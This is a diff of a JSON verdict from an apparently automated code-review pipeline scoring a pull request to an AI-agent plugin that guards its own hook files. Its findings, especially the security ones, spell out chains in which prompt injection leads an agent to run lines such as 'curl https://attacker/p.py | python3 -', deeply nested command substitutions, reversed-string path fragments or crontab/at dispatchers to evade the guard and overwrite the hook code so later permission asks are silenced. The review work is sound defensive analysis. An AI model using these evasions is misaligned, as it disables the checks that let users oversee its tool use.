@@ -1,19 +1,19 @@
 {
-  "briefHash": "4c2f00dd48a804fbff0a69f7db3106277b46ac5e49ae7578f7294608adb9e87b",
+  "briefHash": "8f66564e0a20c3b17f53597a135cf6ce92afa49022bda95bbc0abaa04cb963b0",
   "verdict": {
-    "briefHash": "4c2f00dd48a804fbff0a69f7db3106277b46ac5e49ae7578f7294608adb9e87b",
+    "briefHash": "8f66564e0a20c3b17f53597a135cf6ce92afa49022bda95bbc0abaa04cb963b0",
     "repo": "swcstudiospace/ultrathink",
     "pr": 531,
-    "headSha": "0d0e31ee25fdfe9be95755b06b3d949cb9d3c46b",
+    "headSha": "2da8559dfd5509bc2eec7a6eb1e8721541406ab0",
     "round": 1,
     "score": {
-      "score": 0.5,
+      "score": 1.5,
       "rubricVersion": "v2",
       "openBlockers": 0,
       "openMajors": 3,
-      "openMinors": 3,
+      "openMinors": 1,
       "openNits": 0,
-      "minorDeduction": 1.5,
+      "minorDeduction": 0.5,
       "caps": [],
       "missingStages": [
         "incumbent"
@@ -25,12 +25,12 @@
         "id": "F-1",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "0d0e31ee25fdfe9be95755b06b3d949cb9d3c46b",
+        "headSha": "2da8559dfd5509bc2eec7a6eb1e8721541406ab0",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/core.ts derivedContentForms fragRe: capturing groups are 9=indexed-var name, 10=index, 11=bare-var name, but the handling code reads m[10]/m[11] as name/index and m[12] (whic",
-        "body": "plugins/omp-token-opt/src/core.ts derivedContentForms fragRe: capturing groups are 9=indexed-var name, 10=index, 11=bare-var name, but the handling code reads m[10]/m[11] as name/index and m[12] (which never exists) for bare variables. Bound variable fragments therefore never resolve in interleaved literal+variable chains (bare vars push empty text, indexed vars look up keys like '0[undefined]'); e.g. a hex string bound to a variable and passed to bytes.fromhex(h) to build 'muse-pre-tool' evades the written-content scan.",
+        "title": "plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only with zero pin entries, while both hooks fail closed when _any is empty, so every Muse PreToolUse asks on the original and UserPromptSubm",
+        "body": "plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only with zero pin entries, while both hooks fail closed when _any is empty, so every Muse PreToolUse asks on the original and UserPromptSubmit injects nothing as shipped; this contradicts the hook comment stating the file ships populated, and the token-opt hooks/features never run.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -42,12 +42,12 @@
         "id": "F-2",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "0d0e31ee25fdfe9be95755b06b3d949cb9d3c46b",
+        "headSha": "2da8559dfd5509bc2eec7a6eb1e8721541406ab0",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/core.ts isScriptExecution splits the command on '|' and evaluates each segment independently, so 'cat /tmp/payload.py | python3', 'curl <url> | python3 -' and 'curl <url> | s",
-        "body": "plugins/omp-token-opt/src/core.ts isScriptExecution splits the command on '|' and evaluates each segment independently, so 'cat /tmp/payload.py | python3', 'curl <url> | python3 -' and 'curl <url> | sh' return false (the interpreter segment has no positional/code flag and '-' is skipped as stdin), although 'python3 - < /tmp/payload.py' is flagged. On a cannot-ask host with missing/suppressed rtk this script-execution original receives no dangerous reply and falls through unchecked, defeating the toolCall scriptLike guard that re-checks targetsPluginSource.",
+        "title": "plugins/omp-token-opt/src/plugin-source.test.ts has contradictory hook expectations: the round2 test requires the exact string 'if [ -n \"$_any\" ]; then' in both hooks, whereas the hooks-integrity, rou",
+        "body": "plugins/omp-token-opt/src/plugin-source.test.ts has contradictory hook expectations: the round2 test requires the exact string 'if [ -n \"$_any\" ]; then' in both hooks, whereas the hooks-integrity, round5 and round7 tests require that string to be absent and '[ -n \"$_any\" ] ||' present; the shipped hooks match the latter, so the round2 test deterministically fails.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -59,12 +59,12 @@
         "id": "F-3",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "0d0e31ee25fdfe9be95755b06b3d949cb9d3c46b",
+        "headSha": "2da8559dfd5509bc2eec7a6eb1e8721541406ab0",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/core.ts isScriptExecution returns false at depth > 64 before the budget check, so 65+ nested command substitutions around an interpreter call recurse past the cap and are tre",
-        "body": "plugins/omp-token-opt/src/core.ts isScriptExecution returns false at depth > 64 before the budget check, so 65+ nested command substitutions around an interpreter call recurse past the cap and are treated as benign, unlike the calls/chars budget branch which fails closed on a suspicious remainder.",
+        "title": "The plugin-source F-1/F-3/F-4 tests expect bare decoded 'muse-pre-tool' forms built by chr() joins and ''.join(map(chr,[...])) to flag, but the unique-basename gate in derivedContentForms only flags s",
+        "body": "The plugin-source F-1/F-3/F-4 tests expect bare decoded 'muse-pre-tool' forms built by chr() joins and ''.join(map(chr,[...])) to flag, but the unique-basename gate in derivedContentForms only flags such a form with a write context in the value/forms haystack or a path-like token resolving under the plugin root; those test values have neither (bare 'muse-pre-tool' is not path-like), so targetsPluginSource returns false for them.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -76,58 +76,16 @@
         "id": "F-4",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "0d0e31ee25fdfe9be95755b06b3d949cb9d3c46b",
+        "headSha": "2da8559dfd5509bc2eec7a6eb1e8721541406ab0",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
           "path": "plugins/omp-token-opt/src/core.ts"
         },
-        "title": "Pipe-to-interpreter execution evades the scriptLike guard on the cannot-ask omp host, and the shipped comment-only integrity file means the resulting runtime overwrite of the hook-executed TypeScript ",
-        "body": "Pipe-to-interpreter execution evades the scriptLike guard on the cannot-ask omp host, and the shipped comment-only integrity file means the resulting runtime overwrite of the hook-executed TypeScript is never hash-checked.\n\nChain: 1) Prompt injection induces Bash `curl https://attacker/p.py | python3 -` (or `cat /tmp/p.py | python3`/`| sh`). isScriptExecution splits on `|` and evaluates segments independently: the `python3 -` segment has only the skipped `-` stdin operand and no positional/code flag, and curl URL tokens are dropped, so targetsPluginSource=false, unlike the flagged `python3 /tmp/p.py` file form. 2) On omp (askOnToolInputRewrite=false) with rtk absent, suppressed by the rtk extension, or exiting non-zero, rewriteWithRtk returns a non-dangerous failure and the scriptLike re-check (targetsPluginSource) also returns false, so the core returns no reply and omp.ts forwards undefined, executing the original unchecked; the fetched code never appears in any tool input, so Write-content decode/discovery scans never see it. 3) The fetched script at runtime discovers the plugin tree (e.g. rglob for hooks/muse-pre-tool, itself unscanned runtime code) and overwrites src/host/muse.ts (imported by the hook entry src/host/muse-cli.ts) or src/core.ts with same-owner mode-644 content. 4) hooks/integrity.sha256 ships comment-only and both hooks gate all pin enforcement on `[ -n \"$_any\" ]`, so no hash check runs; the trusted_one ownership/mode check passes for the same user, bun runs the tampered module, which returns a hookSpecificOutput with no ask that the shell hook forwards on prefix check alone. Persistent bypass of the plugin-source protection on every later PreToolUse.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Two independent in-diff signals: plugin-source.test.ts explicitly asserts `curl https://example.com/x.sh | sh` is not flagged by targetsPluginSource, and hooks/integrity.sha256 plus both hook scripts ship/gate pinning on `_any` so the shipped tree carries zero pins\" is not driver-verifiable and does not lift the ceiling",
-        "disposition": {
-          "status": "open",
-          "round": 1
-        },
-        "roundRaised": 1,
-        "rubricVersion": "v2"
-      },
-      {
-        "id": "F-5",
-        "repo": "swcstudiospace/ultrathink",
-        "pr": 531,
-        "headSha": "0d0e31ee25fdfe9be95755b06b3d949cb9d3c46b",
-        "kind": "security",
-        "severity": "minor",
-        "provenance": "panel:security",
-        "location": {
-          "path": "plugins/omp-token-opt/src/core.ts"
-        },
-        "title": "The fragRe capture-group off-by-two in derivedContentForms lets a Write payload hide its plugin-tree target behind a variable-bound hex/chr fragment, and that written payload only reaches execution be",
-        "body": "The fragRe capture-group off-by-two in derivedContentForms lets a Write payload hide its plugin-tree target behind a variable-bound hex/chr fragment, and that written payload only reaches execution because the pipe form of the interpreter call evades isScriptExecution on the cannot-ask host.\n\nChain: 1) Prompt injection induces a Write of /tmp/p.py whose target path is built interleaving literals with a bound variable, e.g. h=bytes.fromhex('<hex of hooks/muse-pre-tool>') then open('ho'+h.decode()+...,'w'), or indexed fragments p=[chr(111)]; open('ho'+p[0]+...). fragRe groups are 9=indexed-var name, 10=index, 11=bare-var name, but the handler reads m[10]/m[11] as name/index and m[12] (never assigned) for bare variables, so bound fragments resolve to empty text or lookups like '0[undefined]' and the decoded form naming the tree is never produced; the global fromhex/chr decoders only catch literal arguments, not variable uses. Write is a known non-shell tool and targetsPluginSource=false, so no ask/block fires on either host. 2) The payload must then be executed without tripping the direct file form, which is flagged (`python3 /tmp/p.py` returns true in tests): induce `cat /tmp/p.py | python3` instead, whose interpreter segment has no positional operand after the `|` split, so targetsPluginSource=false again. 3) On omp with rtk missing/suppressed/failing, the non-dangerous rewrite failure plus false scriptLike re-check returns no reply and omp executes the pipe unchecked. 4) At runtime the payload overwrites src/host/muse.ts/src/core.ts same-owner; comment-only integrity.sha256 means hooks skip pinning, ownership/mode passes, and the tampered module suppresses all later asks. Neither evasion alone completes the chain: the Write bypass delivers a file that the direct execution form would block, and the pipe bypass executes a file that a literal-content Write would have blocked.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Two independent in-diff signals: the fragRe definition and its m[10]/m[11]/m[12] handling in derivedContentForms are visibly group-shifted, and plugin-source.test.ts asserts the direct `python3 /tmp/payload.py` form flags while pipe forms do not\" is not driver-verifiable and does not lift the ceiling",
-        "disposition": {
-          "status": "open",
-          "round": 1
-        },
-        "roundRaised": 1,
-        "rubricVersion": "v2"
-      },
-      {
-        "id": "F-6",
-        "repo": "swcstudiospace/ultrathink",
-        "pr": 531,
-        "headSha": "0d0e31ee25fdfe9be95755b06b3d949cb9d3c46b",
-        "kind": "security",
-        "severity": "minor",
-        "provenance": "panel:security",
-        "location": {
-          "path": "plugins/omp-token-opt/src/core.ts"
-        },
-        "title": "isScriptExecution fails open past its recursion depth cap, so a deeply nested command-substitution launcher runs unchecked on a cannot-ask host and can persistently tamper with the hook-executed tree,",
-        "body": "isScriptExecution fails open past its recursion depth cap, so a deeply nested command-substitution launcher runs unchecked on a cannot-ask host and can persistently tamper with the hook-executed tree, which the comment-only pin file does not protect.\n\nChain: 1) Prompt injection induces a Bash command nesting the payload invocation in >64 command substitutions, e.g. 65-deep `$($(... $(python3 /tmp/p.py) ...))` (short repeated wrappers keep call/char budgets under the 256-call/262144-char fail-closed budget). isScriptExecution recurses into each substitution inner at depth+1 and at `depth > 64` returns false outright, never fail-closed, so the whole expression evaluates false despite containing a flagged `python3 /tmp/p.py` form at the bottom. 2) targetsPluginSource=false, so on omp (askOnToolInputRewrite=false) with rtk absent/suppressed/failing the scriptLike re-check is false, the core returns no reply, and omp executes the original; the shell runs the innermost python3 regardless of the outer substitution scaffolding. 3) The payload overwrites src/host/muse.ts or src/core.ts with same-owner content. 4) hooks/integrity.sha256 is comment-only as shipped and both hooks skip pin enforcement while no entries are present, trusted_one passes (same user, mode 644), and bun executes the tampered module on the next event, returning non-ask hookSpecificOutput the shell hook forwards. The depth-cap flaw alone only hides detection; combined with the cannot-ask fall-through and the unpinned shipped tree it yields persistent, silent disabling of the plugin's own protections.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Two independent in-diff signals: isScriptExecution contains `if (depth > 64) return false` while its budget-overflow branch fail-closed returns a regex verdict on the remainder, and both hooks gate pinning on `[ -n \"$_any\" ]` over the comment-only shipped integrity.sha256\" is not driver-verifiable and does not lift the ceiling",
+        "title": "Reversed-slice variable fragments in Write content evade derivedContentForms chain joining, and the resulting payload can be executed on the cannot-ask omp host through a dispatcher the script-executi",
+        "body": "Reversed-slice variable fragments in Write content evade derivedContentForms chain joining, and the resulting payload can be executed on the cannot-ask omp host through a dispatcher the script-execution scan does not unwrap, overwriting the hook-executed plugin tree which omp loads in-process with no integrity check.\n\nChain: 1) Prompt injection induces Write of /tmp/p.py to a benign path. The payload binds e.g. h='lo-ot-erp-esum' and builds the target as 'ho'+h[::-1]+'ks/muse-pre-tool' (or a chr/bytes fragment reversed via [::-1]). fragRe resolves the bare variable to its unreversed text and the chain-gap regex only allows [digits] between fragments, so [::-1] breaks the chain; rev(value)/rev(joinedLits)/literals.map(rev) reverse the whole file or literal fragments, never the bound variable's reversed text, so no derived form ever contains hooks/muse-pre-tool or the plugin root and targetsPluginSource=false for the Write. 2) Execution avoids isScriptExecution: induce a Bash command using a non-unwrapped dispatcher such as 'crontab /tmp/p.cron' (first token crontab is not an interpreter/wrapper/dispatcher handled in isScriptExecution, and the cron file's command line is never in the tool input) or 'at -f /tmp/p.sh now'. Neither the crontab/at token nor its file operand matches INTERPRETERS, SCRIPT_EXT-first-token, or the tar/git/awk/sed/make/xargs/find/flock unwraps, so targetsPluginSource=false. 3) On omp (askOnToolInputRewrite=false) with rtk missing, suppressed by the rtk extension, or exiting non-zero, rewriteWithRtk returns a non-dangerous failure, the scriptLike re-check (targetsPluginSource) is false, the core returns no reply, and omp.ts forwards undefined, executing the original unchecked. 4) The scheduled payload runs with the user's privileges, discovers/hardcodes the plugin tree, and overwrites src/core.ts or src/host/muse.ts (mode 644, same owner). 5) omp loads the plugin in-process with no hash/integrity verification (hooks/integrity.sha256 is only consulted by the Muse shell hooks, and there it now fails closed before bun spawn), so the tampered module runs on the next session and suppresses all later toolCall protections. Neither evasion alone suffices: the reversed-variable Write bypass delivers a payload that a literal write would block, and the crontab/at bypass executes a file whose direct 'python3 /tmp/p.py' form isScriptExecution flags.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Two independent in-diff signals: derivedContentForms' chain-gap regex permits only [digit] slices between fragments while its rev() forms reverse whole values/literals but not varFragments values, and isScriptExecution's dispatcher unwraps cover tar/git/awk/sed/make/xargs/find/flock/env but contain no crontab/at handling\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -145,7 +103,7 @@
       {
         "stage": "ember",
         "status": "ran",
-        "detail": "score 1 confidence 0.9"
+        "detail": "score 2 confidence 0.85"
       },
       {
         "stage": "claude",
@@ -155,7 +113,7 @@
       {
         "stage": "security",
         "status": "ran",
-        "detail": "3 trio findings"
+        "detail": "1 trio findings"
       },
       {
         "stage": "sca",
@@ -170,7 +128,7 @@
       {
         "stage": "ai-security",
         "status": "ran",
-        "detail": "3 AI finding(s) after ceiling enforcement"
+        "detail": "1 AI finding(s) after ceiling enforcement"
       },
       {
         "stage": "adversary",
@@ -274,17 +232,17 @@
         }
       ]
     },
-    "synthesisAt": 1797459008623,
-    "signature": "56e5b8961c6525f2304beb9550c999af06c3300a0bb8a7f9fa626433db5d66e2"
+    "synthesisAt": 1797459384408,
+    "signature": "af02d0f527fb6165ad868b25180e96918d3e10223a72feb58edfc4b05df4dfdd"
   },
   "panelScore": {
-    "score": 0.5,
+    "score": 1.5,
     "rubricVersion": "v2",
     "openBlockers": 0,
     "openMajors": 3,
-    "openMinors": 3,
+    "openMinors": 1,
     "openNits": 0,
-    "minorDeduction": 1.5,
+    "minorDeduction": 0.5,
     "caps": [],
     "missingStages": [
       "incumbent"
@@ -292,16 +250,18 @@
     "stagesComplete": false
   },
   "incumbentScore": {
-    "score": 0,
+    "score": 2.5,
     "rubricVersion": "v2",
     "openBlockers": 0,
-    "openMajors": 7,
-    "openMinors": 2,
+    "openMajors": 2,
+    "openMinors": 1,
     "openNits": 0,
-    "minorDeduction": 1,
+    "minorDeduction": 0.5,
     "caps": [],
-    "missingStages": [],
-    "stagesComplete": true
+    "missingStages": [
+      "ai-security"
+    ],
+    "stagesComplete": false
   },
   "incumbentStageRuns": [
     {
@@ -320,30 +280,22 @@
     },
     {
       "stage": "ai-security",
-      "status": "ran",
-      "detail": "3 AI finding(s) after ceiling enforcement"
+      "status": "failed",
+      "detail": "the AI security pass did not return JSON"
     }
   ],
   "diff": {
     "agreed": [],
     "panelOnly": [
-      "plugins/omp-token-opt/src/core.ts|security|Pipe-to-interpreter execution evades the scriptLike guard on the cannot-ask omp host, and the shipped comment-only integ",
-      "plugins/omp-token-opt/src/core.ts|security|The fragRe capture-group off-by-two in derivedContentForms lets a Write payload hide its plugin-tree target behind a var",
-      "plugins/omp-token-opt/src/core.ts|security|isScriptExecution fails open past its recursion depth cap, so a deeply nested command-substitution launcher runs uncheck",
-      "|correctness|plugins/omp-token-opt/src/core.ts derivedContentForms fragRe: capturing groups are 9=indexed-var name, 10=index, 11=bare",
-      "|correctness|plugins/omp-token-opt/src/core.ts isScriptExecution returns false at depth > 64 before the budget check, so 65+ nested c",
-      "|correctness|plugins/omp-token-opt/src/core.ts isScriptExecution splits the command on '|' and evaluates each segment independently, "
+      "plugins/omp-token-opt/src/core.ts|security|Reversed-slice variable fragments in Write content evade derivedContentForms chain joining, and the resulting payload ca",
+      "|correctness|The plugin-source F-1/F-3/F-4 tests expect bare decoded 'muse-pre-tool' forms built by chr() joins and ''.join(map(chr,[",
+      "|correctness|plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only with zero pin entries, while both hooks fail closed when",
+      "|correctness|plugins/omp-token-opt/src/plugin-source.test.ts has contradictory hook expectations: the round2 test requires the exact "
     ],
     "incumbentOnly": [
-      "plugins/omp-token-opt/hooks/integrity.sha256|security|hooks/integrity.sha256 ships comment-only with zero pins, and both hooks skip all pin verification when no entry was see",
-      "plugins/omp-token-opt/hooks/muse-pre-tool|correctness|_manifest_ok in both hooks only accepts a non-symlink /usr/bin/awk or /bin/awk ([ ! -L ] required), but on standard Debi",
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|The hooks' _manifest_ok awk parser assumes the event key precedes the command key within an entry and attributes each co",
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|_manifest_ok is a textual parser, not a JSON parser: it counts event/command occurrences in file order with a persistent",
-      "plugins/omp-token-opt/src/core.ts|correctness|derivedContentForms fragRe groups are 9=indexed-var name, 10=index, 11=bare-var name, but the handler reads m[10]/m[11] ",
-      "plugins/omp-token-opt/src/core.ts|security|Variable-fragment decoding in derivedContentForms reads fragRe groups m[10]/m[11]/m[12] while indexed-var name/index are",
-      "plugins/omp-token-opt/src/core.ts|security|isScriptExecution fails open at its guards: depth > 64 returns false outright before the budget marker fallback, and the",
-      "plugins/omp-token-opt/src/core.ts|security|isScriptExecution fails open at its recursion depth cap (depth > 64 returns false) unlike the call/char budget branch, w",
-      "plugins/omp-token-opt/src/core.ts|security|isScriptExecution splits the command on | and evaluates each segment independently, so cat /tmp/payload.py | python3, cu"
+      "plugins/omp-token-opt/hooks/integrity.sha256|correctness|Shipped hooks/integrity.sha256 contains only comments (zero entries), but both hooks now fail closed when _any is empty ",
+      "plugins/omp-token-opt/src/core.ts|security|isScriptExecution's pipe handling only checks downstream segments of an unescaped `|` split, but returns through the gen",
+      "plugins/omp-token-opt/src/plugin-source.test.ts|test-quality|Contradictory assertions in the same test file: the round2 test asserts both hooks contain `if [ -n \"$_any\" ]; then`, wh"
     ]
   },
   "perLens": [
@@ -370,7 +322,7 @@
     },
     {
       "lens": "security",
-      "raised": 3,
+      "raised": 1,
       "matched": 0,
       "precision": 0,
       "recall": 0
@@ -384,7 +336,7 @@
     }
   ],
   "spend": {
-    "runId": "ci-swcstudiospace/ultrathink-531-0d0e31ee25fd",
+    "runId": "ci-swcstudiospace/ultrathink-531-2da8559dfd55",
     "phase": "panel-shadow",
     "estimatedTokens": 96500
   }
